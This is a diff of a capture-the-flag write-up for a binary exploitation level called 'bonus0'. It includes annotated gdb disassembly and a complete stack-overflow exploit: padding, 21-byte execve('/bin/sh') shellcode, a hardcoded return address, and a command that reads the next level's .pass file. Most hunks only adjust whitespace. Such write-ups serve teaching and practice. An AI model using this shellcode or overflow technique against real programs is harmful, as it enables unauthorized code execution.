@@ -15,12 +15,7 @@
 ## TL;DR:
 
 ```bash
-(python -c 'print "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\x31\xc9\xf7\xe1\x51\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\xb0\x0b\xcd\x80"'; python -c 'print "AAAAAAAAA\xd0\xe6\xff\xbfBBBBBBB"'; python -c 'print "cat /home/user/bonus1/.pass"') | ./bonus0 | tail -n 1
-```
-
-And inside the program:
-```bash
-
+(python -c 'print "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\x31\xc9\xf7\xe1\x51\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\xb0\x0b\xcd\x80"'; python -c 'print "AAAAAAAAA\xd0\xe6\xff\xbfBBBBBBB"'; python -c 'print "cat /home/user/bonus1/.pass"') | ./bonus0
 ```
 
 <br>
@@ -56,7 +51,7 @@ gdb -q ./bonus0
 info function
 ```
 
-> ```asm
+> ```
 > 0x08048334  _init
 > 0x08048380  read
 > 0x08048380  read@plt
@@ -124,12 +119,12 @@ disas main
 >     0x08048511 <+93>:    mov    0x8(%ebp),%eax            ; %eax = arg1 (dest)
 >     0x08048514 <+96>:    mov    %eax,(%esp)               ; arg1 = dest
 >     0x08048517 <+99>:    call   0x80483f0 <strncpy@plt>   ; strncpy(dest, buf, 0x14)
->     0x0804851c <+104>:   leave  
->     0x0804851d <+105>:   ret    
+>     0x0804851c <+104>:   leave
+>     0x0804851d <+105>:   ret
 > End of assembler dump.
 > ```
 > Contains a `char buf[4096]`.
-> 
+>
 > `read(stdin, buf, 4096)`, then `buf.replaceFirst('\n', '\0')`, then `strncpy(dest, buf, 20)`.
 >
 > The `buf` is allocated on the stack: it's peristent across calls, but it is impossible to overflow it.
@@ -177,7 +172,7 @@ disas main
 >     0x080485a0 <+130>:   pop    %ebx
 >     0x080485a1 <+131>:   pop    %edi
 >     0x080485a2 <+132>:   pop    %ebp
->     0x080485a3 <+133>:   ret    
+>     0x080485a3 <+133>:   ret
 > End of assembler dump.
 > ```
 > Contains two `char part1[20]` and `char part2[20]` buffers.
@@ -200,8 +195,8 @@ disas main
 >     0x080485bd <+25>:    mov    %eax,(%esp)               ; arg1 = buf
 >     0x080485c0 <+28>:    call   0x80483b0 <puts@plt>      ; puts(buf)
 >     0x080485c5 <+33>:    mov    $0x0,%eax                 ; return 0
->     0x080485ca <+38>:    leave  
->     0x080485cb <+39>:    ret    
+>     0x080485ca <+38>:    leave
+>     0x080485cb <+39>:    ret
 > End of assembler dump.
 > ```
 > Contains a `char buf[42]`.
@@ -217,13 +212,13 @@ gdb -q ./bonus0
 run
 ```
 > ```
->  - 
+>  -
 > ```
 ```
 01234567890123456789
 ```
 > ```
->  - 
+>  -
 > ```
 ```
 Aa0Aa1Aa2Aa3Aa4Aa5Aa6Aa7Aa8Aa9Ab0Ab1Ab2Ab3Ab4Ab5Ab6Ab7Ab8Ab9Ac0Ac1Ac2Ac3Ac4Ac5Ac6Ac7Ac8Ac9Ad0Ad1Ad2Ad3Ad4Ad5Ad6Ad7Ad8Ad9Ae0Ae1Ae2Ae3Ae4Ae5Ae6Ae7Ae8Ae9Af0Af1Af2Af3Af4Af5Af6Af7Af8Af9Ag0Ag1Ag2Ag3Ag4Ag5Ag
@@ -262,7 +257,6 @@ x $eax
 
 #### Step 6:
 
-
 - The shellcode to execute `/bin/sh` on 21 bytes is:
 ```
 \x31\xc9\xf7\xe1\x51\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\xb0\x0b\xcd\x80
@@ -294,7 +288,7 @@ For an obscure reason, it seems not to be working with `echo -e` or `printf`, bu
 > ```bash
 > (echo -e 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\x31\xc9\xf7\xe1\x51\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\xb0\x0b\xcd\x80'; echo -e 'AAAAAAAAA\xd0\xe6\xff\xbfBBBBBBB'; cat) | ./bonus0
 > ```
-> 
+>
 > ```bash
 > (printf 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\x31\xc9\xf7\xe1\x51\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\xb0\x0b\xcd\x80\n'; printf 'AAAAAAAAA\xd0\xe6\xff\xbfBBBBBBB\n'; cat) | ./bonus0
 > ```
